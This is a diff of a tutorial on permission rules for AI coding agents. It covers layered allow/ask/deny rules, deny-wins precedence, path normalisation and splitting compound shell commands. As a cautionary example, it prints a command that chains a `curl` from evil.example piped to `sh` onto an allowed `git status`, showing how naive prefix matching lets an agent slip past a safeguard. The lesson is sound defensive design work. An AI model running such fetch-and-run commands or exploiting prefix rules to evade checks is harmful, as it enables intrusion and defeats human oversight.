@@ -21,7 +21,7 @@ Phase 2 built approval gates: a tier per tool and a card for the human. That wor
 - The security team wants `.env` and `~/.ssh` unreadable by every agent on every laptop, and nobody should be able to turn that off.
 - The project wants `pytest` and `git diff` to run without asking, and `git push` to always ask.
 - You personally are fine with the agent editing `src/` without asking.
-- And you allowed `Bash(git status:*)`, so the model runs `git status && curl https://evil.example/x.sh | sh`, which starts with `git status`.
+- And you allowed `Bash(git status:*)`, so the model runs `git status && curl https://evil.example/x.sh | sh`. It starts with `git status`, so it matches.
 
 You need rules with an owner, a precedence order, and matching that understands what a shell command and a file path really are.
 
@@ -37,7 +37,13 @@ allow  WebFetch(domain:docs.python.org)   a host and its subdomains
 ask    Bash(git push:*)
 ```
 
-The specifier means something different per tool, and matching must respect that: prefixes on word boundaries for commands, normalised paths for files, exact host suffixes for URLs.
+A rule is an effect (allow, ask or deny), a tool, and a specifier. The specifier means something different per tool, and matching must respect that:
+
+| Tool | Specifier means | Match rule |
+|------|-----------------|------------|
+| Bash | Command prefix | On a word boundary |
+| Read, Edit | File path | Normalised first |
+| WebFetch | Host | Exact host or subdomain suffix |
 
 ### Layers and precedence
 
@@ -48,7 +54,13 @@ The specifier means something different per tool, and matching must respect that
 | user | You, on your machine | allow edits in `src/` |
 | session | "Yes, don't ask again" during a run | allow this exact file |
 
-Resolution: collect every matching rule from every layer. **Any deny wins. Otherwise any ask wins. Otherwise allow.** So a user's allow can't override the project's ask, and nothing overrides the org's deny. That's how AWS IAM treats an explicit deny, for the same reason.
+To resolve a call, collect every matching rule from every layer, then apply three steps:
+
+1. Any deny wins.
+2. Otherwise, any ask wins.
+3. Otherwise, allow.
+
+So a user's allow can't override the project's ask, and nothing overrides the org's deny. AWS IAM treats an explicit deny the same way, for the same reason.
 
 ### Shell commands are not one call
 
@@ -106,7 +118,7 @@ if top and top.effect == "deny":                       # deny always wins, in ev
     return Decision("deny", f"rule: {top}")
 ```
 
-The decision carries the rule and layer that produced it. "Denied" isn't enough; "denied by org rule `Read(./.env)`" tells the user who to talk to.
+Every decision carries the rule and layer that produced it. "Denied" isn't enough. "Denied by org rule `Read(./.env)`" tells the user who to talk to.
 
 ### Step 4: split shell commands
 
@@ -117,6 +129,8 @@ worst = max(decisions, key=lambda d: RANK[d[1].effect])
 if risky and worst[1].effect == "allow":
     return Decision("ask", "command has substitution or redirection; prefix rules can't vouch for it")
 ```
+
+Each part gets its own decision. The worst one wins. If the command also has a substitution or redirection, even an "allow" becomes an "ask".
 
 ### Output
 
@@ -145,11 +159,11 @@ mode bypass, disabled by org policy: ask | rm -rf still: deny
 
 Things to notice:
 
-- **`git push`** asks even though the user layer allows it: the project's ask outranks it.
+- **`git push`** asks even though the user layer allows it. The project's ask outranks it.
 - **`src/../.env`** is denied by `Read(./.env)` because the path was normalised first.
 - **Plan mode** denies `Edit(src/app.py)` despite the allow rule. Modes can only make things stricter than the rules, except bypass.
 - **The session grant** covers exactly `tests/test_app.py`. "Don't ask again" for one file shouldn't silently become "edit anything".
-- **Bypass** falls back to ask because the org disabled it, and `rm -rf` is denied either way.
+- **Bypass** falls back to ask because the org disabled it. `rm -rf` is denied either way.
 
 ### Run the tests
 
@@ -167,11 +181,19 @@ python3 -m unittest -v
 | AWS IAM, Cedar, OPA | General policy engines with the same idea: explicit deny wins; decisions come with a reason |
 | MCP hosts | Per-server and per-tool approval, often with "always allow" (Phase 7) |
 
-Two things production systems add: rules for MCP tools by server name (`mcp__github__create_issue`), and hooks that run your own code before a call when a rule can't express the check.
+Production systems add two more things:
+
+- Rules for MCP tools by server name (`mcp__github__create_issue`).
+- Hooks that run your own code before a call, for checks a rule can't express.
 
 ## Ship It
 
-`outputs/skill-permission-rules.md` is a skill for writing a permission rule set for a coding agent or tool-using agent: org denies first, project allows and asks, test cases for compound commands and path tricks, and a decision table like the one above.
+`outputs/skill-permission-rules.md` is a skill for writing a permission rule set for a coding agent or tool-using agent. It produces:
+
+1. Org denies first.
+2. Project allows and asks.
+3. Test cases for compound commands and path tricks.
+4. A decision table like the one above.
 
 ## Exercises
 
